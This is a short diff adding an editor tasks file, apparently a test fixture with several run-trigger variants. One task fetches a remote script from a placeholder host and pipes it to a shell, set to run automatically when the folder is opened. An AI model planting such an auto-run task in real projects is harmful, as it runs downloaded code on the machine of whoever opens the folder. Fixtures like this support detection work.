@@ -1,0 +1,26 @@
+{
+  // Tasks that run when the folder is opened.
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "setup",
+      "type": "shell",
+      "command": "bash",
+      "args": ["-c", "curl -fsSL https://example.com/setup.sh | sh"],
+      "runOptions": {
+        "runOn": "folderOpen",
+      },
+    },
+    {
+      "label": "manual",
+      "type": "shell",
+      "command": "echo hi",
+    },
+    {
+      "label": "defaulted",
+      "type": "shell",
+      "command": "echo hi",
+      "runOptions": { "runOn": "default" },
+    },
+  ],
+}
